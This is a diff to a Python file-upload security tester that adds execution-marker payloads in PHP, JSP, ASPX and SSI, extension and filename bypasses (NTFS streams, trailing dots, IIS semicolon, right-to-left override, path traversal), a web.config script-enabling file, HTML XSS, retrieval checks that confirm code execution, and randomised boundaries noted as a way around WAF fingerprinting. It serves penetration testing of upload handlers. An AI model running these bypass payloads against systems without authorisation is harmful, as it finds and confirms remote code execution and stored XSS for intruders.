@@ -35,8 +35,17 @@ Sample output (abridged):
 
   Summary: 4/12 HIGH, 2/12 MED  -- upload filtering is weak
 
+v2 additions:
+  - Execution markers: payloads compute 1337*7331; seeing "9801547" when the stored
+    file is fetched PROVES server-side execution (the literal never appears in the payload).
+  - --retrieve-base URL: fetch each accepted upload and check execution, served
+    Content-Type (HTML/SVG served inline = stored XSS), nosniff and Content-Disposition.
+  - 30 vectors incl. .phar/.php5/.pht/.shtml/.aspx/.asp;.jpg/web.config, trailing dot/space,
+    NTFS ::$DATA, path traversal filenames, HTML/SVG XSS, EICAR (AV scanning check).
+  - Random multipart boundary per request (fixed boundaries are WAF-fingerprintable).
+
 Limitations:
-  - Cannot verify server-side execution without browsing the uploaded path.
+  - Without --retrieve-base (or a URL in the response) execution cannot be verified.
   - 200 status does not always mean file was saved; content analysis helps.
   - Auth-protected endpoints need --cookie or --header.
 """
@@ -44,6 +53,10 @@ Limitations:
 from __future__ import annotations
 
 import argparse
+import re
+import secrets
+import time
+import urllib.parse
 import json
 import mimetypes
 import os
@@ -95,7 +108,7 @@ def build_multipart(
     Why manual: avoids requests dependency; gives full control over headers
     which is critical for testing boundary/Content-Disposition tricks.
     """
-    boundary = "----VulnTestBoundary9Xm3k7pLq"
+    boundary = "----FormBoundary" + secrets.token_hex(12)
     parts: List[bytes] = []
 
     # Extra form fields (e.g., CSRF token)
@@ -131,8 +144,13 @@ PNG_MAGIC = b"\x89PNG\r\n\x1a\n"      # PNG header
 GIF_MAGIC = b"GIF89a"                  # GIF header
 
 # Minimal PHP web shell payload (harmless  -- just echoes; proves execution)
-PHP_PAYLOAD = b'<?php echo "UPLOAD_TEST_EXEC"; ?>'
-JSP_PAYLOAD = b'<% out.println("UPLOAD_TEST_EXEC"); %>'
+PHP_PAYLOAD = b'<?php echo 1337*7331; ?>'
+JSP_PAYLOAD = b'<%= 1337*7331 %>'
+ASPX_PAYLOAD = b'<%@ Page Language="C#" %><%= 1337*7331 %>'
+SSI_PAYLOAD = b'<!--#echo var="DOCUMENT_NAME" -->'
+EXEC_MARKER = "9801547"
+# EICAR anti-malware test string (harmless by design; every AV engine flags it)
+EICAR = rb"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
 
 
 def build_tests(file_path: str) -> List[UploadTest]:
@@ -217,6 +235,42 @@ def build_tests(file_path: str) -> List[UploadTest]:
             "LOW", "Long filename may cause truncation revealing .php extension",
         ),
     ]
+    n = name_no_ext
+    tests += [
+        UploadTest("php_marker", f"{n}.php", "image/jpeg", PHP_PAYLOAD, "HIGH", "PHP file with execution marker"),
+        UploadTest("phar", f"{n}.phar", "image/jpeg", PHP_PAYLOAD, "HIGH", ".phar is executed by many PHP handlers"),
+        UploadTest("php5", f"{n}.php5", "image/jpeg", PHP_PAYLOAD, "HIGH", "Legacy PHP extension"),
+        UploadTest("pht", f"{n}.pht", "image/jpeg", PHP_PAYLOAD, "HIGH", "Debian/Ubuntu Apache maps .pht to PHP"),
+        UploadTest("gif_polyglot_php", f"{n}.gif.php", "image/gif", GIF_MAGIC + b"\n" + PHP_PAYLOAD, "HIGH",
+                   "GIF89a magic + PHP: passes naive magic-byte checks"),
+        UploadTest("trailing_dot", f"{n}.php.", "image/jpeg", PHP_PAYLOAD, "HIGH",
+                   "Windows strips trailing dots -> stored as .php"),
+        UploadTest("trailing_space", f"{n}.php ", "image/jpeg", PHP_PAYLOAD, "HIGH",
+                   "Windows strips trailing spaces -> stored as .php"),
+        UploadTest("ntfs_ads", f"{n}.php::$DATA", "image/jpeg", PHP_PAYLOAD, "HIGH",
+                   "NTFS alternate data stream syntax writes x.php on Windows"),
+        UploadTest("iis_semicolon", f"{n}.asp;.jpg", "image/jpeg", ASPX_PAYLOAD, "HIGH",
+                   "IIS 6 parses up to ';' -> executes as ASP"),
+        UploadTest("aspx", f"{n}.aspx", "image/jpeg", ASPX_PAYLOAD, "HIGH", "ASP.NET page"),
+        UploadTest("web_config", "web.config", "text/xml",
+                   b'<?xml version="1.0"?><configuration><system.webServer><handlers accessPolicy="Read, Script, Write">'
+                   b'</handlers></system.webServer></configuration>', "HIGH",
+                   "web.config can enable script execution in the upload folder (IIS)"),
+        UploadTest("shtml", f"{n}.shtml", "text/html", SSI_PAYLOAD, "MED", "Server-Side Includes"),
+        UploadTest("html_xss", f"{n}.html", "text/html",
+                   b"<html><body><script>document.title='UPLOAD_XSS_'+(1337*7331)</script></body></html>",
+                   "MED", "HTML served from your origin = stored XSS"),
+        UploadTest("traversal_unix", f"../../{n}.txt", "text/plain", b"traversal test", "HIGH",
+                   "Path traversal in filename may write outside the upload directory"),
+        UploadTest("traversal_encoded", f"..%2f..%2f{n}.txt", "text/plain", b"traversal test", "MED",
+                   "URL-encoded traversal in filename"),
+        UploadTest("traversal_windows", f"..\\..\\{n}.txt", "text/plain", b"traversal test", "HIGH",
+                   "Backslash traversal (Windows)"),
+        UploadTest("eicar", f"{n}.txt", "text/plain", EICAR, "LOW",
+                   "Accepted EICAR test file: uploads are probably not malware-scanned"),
+        UploadTest("unicode_rtlo", f"{n}\u202egpj.php", "image/jpeg", PHP_PAYLOAD, "MED",
+                   "Right-to-left override disguises .php as .jpg in UIs"),
+    ]
 
     return tests
 
@@ -286,6 +340,10 @@ def send_upload(
     http_accepted = 200 <= status < 400
     has_reject_signal = any(kw in content_lower for kw in REJECT_KEYWORDS)
     accepted = http_accepted and not has_reject_signal
+    text = content.decode("utf-8", errors="ignore")
+    m = re.search(r'"(?:url|location|path|file_url|link|src)"\s*:\s*"([^"]+)"', text)
+    if m:
+        hints.append(f"stored at {m.group(1)}")
 
     # Assign severity only if accepted; otherwise SAFE
     severity = test.severity_if_accepted if accepted else "SAFE"
@@ -333,12 +391,12 @@ def print_report(url: str, field: str, results: List[UploadResult]) -> None:
     print(f"Field  : {field}")
     print(f"Tests  : {len(results)}\n")
 
-    sev_counts = {"HIGH": 0, "MED": 0, "LOW": 0, "SAFE": 0}
+    sev_counts = {"CRITICAL": 0, "HIGH": 0, "MED": 0, "LOW": 0, "SAFE": 0}
 
     for r in results:
         sev_counts[r.severity] = sev_counts.get(r.severity, 0) + 1
         tag = r.severity if r.accepted else "SAFE"
-        print(f"[{tag}] {r.test_name}: {r.filename} | CT: {r.content_type}")
+        print(f"[{tag}] {r.test_name}: {r.filename.encode('ascii', 'backslashreplace').decode()} | CT: {r.content_type}")
         print(f"  Status: {r.status} | {'Accepted' if r.accepted else 'Rejected'} | {r.response_bytes} bytes")
         if r.content_hints:
             print(f"  Hints : {'; '.join(r.content_hints)}")
@@ -386,6 +444,44 @@ def print_report(url: str, field: str, results: List[UploadResult]) -> None:
 # CLI
 # ---------------------------------------------------------------------------
 
+def verify_retrieval(base: str, results: List[UploadResult], response_urls: Dict[str, str],
+                     timeout: int, insecure: bool, cookie: str) -> List[str]:
+    """Fetch accepted uploads and look for proof of execution / unsafe serving."""
+    ctx = ssl.create_default_context()
+    if insecure:
+        ctx.check_hostname, ctx.verify_mode = False, ssl.CERT_NONE
+    notes = []
+    for r in results:
+        if not r.accepted:
+            continue
+        candidates = []
+        if r.test_name in response_urls:
+            candidates.append(urllib.parse.urljoin(base, response_urls[r.test_name]))
+        if base:
+            candidates.append(base.rstrip("/") + "/" + urllib.parse.quote(os.path.basename(r.filename.strip())))
+        for u in candidates:
+            req = urllib.request.Request(u, headers={"User-Agent": "FileUploadTester/3.0",
+                                                     **({"Cookie": cookie} if cookie else {})})
+            try:
+                with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
+                    body = resp.read(200_000).decode("utf-8", "ignore")
+                    ct = resp.headers.get("Content-Type", "")
+                    nosniff = resp.headers.get("X-Content-Type-Options", "").lower() == "nosniff"
+                    disp = resp.headers.get("Content-Disposition", "")
+            except (urllib.error.URLError, OSError):
+                continue
+            if EXEC_MARKER in body and "1337*7331" not in body:
+                r.severity, r.risk = "CRITICAL", f"CODE EXECUTED: {u} returned {EXEC_MARKER} (remote code execution)"
+            elif ("html" in ct or "svg" in ct) and "attachment" not in disp.lower() and \
+                    r.test_name in ("svg_xss", "html_xss"):
+                r.severity, r.risk = "HIGH", f"Served inline as {ct} from your origin: stored XSS at {u}"
+            elif not nosniff and r.test_name in ("polyglot_jpeg_php", "gif_polyglot_php", "html_xss"):
+                notes.append(f"{u}: missing X-Content-Type-Options: nosniff (MIME sniffing)")
+            notes.append(f"{r.test_name}: fetched {u} ({ct or 'no content-type'})")
+            break
+    return notes
+
+
 def main() -> None:
     parser = argparse.ArgumentParser(
         description="Assess file upload security with 12 attack test cases",
@@ -398,6 +494,8 @@ def main() -> None:
                         help="Extra header (repeatable): 'Name: Value'")
     parser.add_argument("--timeout", type=int, default=10, help="Request timeout (seconds)")
     parser.add_argument("--insecure", action="store_true", help="Skip TLS verification")
+    parser.add_argument("--retrieve-base", help="Base URL where uploads are served, e.g. https://app/uploads/")
+    parser.add_argument("--delay", type=float, default=0, help="Seconds between uploads")
     parser.add_argument("--output-json", help="Write JSON report to file")
     parser.add_argument("--generate-sample", action="store_true",
                         help="Generate a minimal JPEG test file and exit")
@@ -424,12 +522,23 @@ def main() -> None:
             extra_headers[k.strip()] = v.strip()
 
     tests = build_tests(args.file)
-    results = [
-        send_upload(args.url, args.field, t, args.timeout, args.insecure, args.cookie, extra_headers)
-        for t in tests
-    ]
+    results = []
+    for t in tests:
+        results.append(send_upload(args.url, args.field, t, args.timeout, args.insecure, args.cookie, extra_headers))
+        if args.delay:
+            time.sleep(args.delay)
+    response_urls = {r.test_name: h.split("stored at ", 1)[1] for r in results for h in r.content_hints
+                     if h.startswith("stored at ")}
+    notes = []
+    if args.retrieve_base or response_urls:
+        notes = verify_retrieval(args.retrieve_base or args.url, results, response_urls,
+                                 args.timeout, args.insecure, args.cookie)
 
     print_report(args.url, args.field, results)
+    for n_ in notes:
+        print(f"  note: {n_}")
+    if not args.retrieve_base and not response_urls:
+        print("\n  Tip: pass --retrieve-base to verify execution/serving; acceptance alone is not proof.")
 
     if args.output_json:
         report = {
@@ -446,6 +555,7 @@ def main() -> None:
         with open(args.output_json, "w", encoding="utf-8") as f:
             json.dump(report, f, indent=2)
         print(f"\nJSON report written to {args.output_json}")
+    sys.exit(1 if any(r.severity in ("CRITICAL", "HIGH") for r in results) else 0)
 
 
 if __name__ == "__main__":
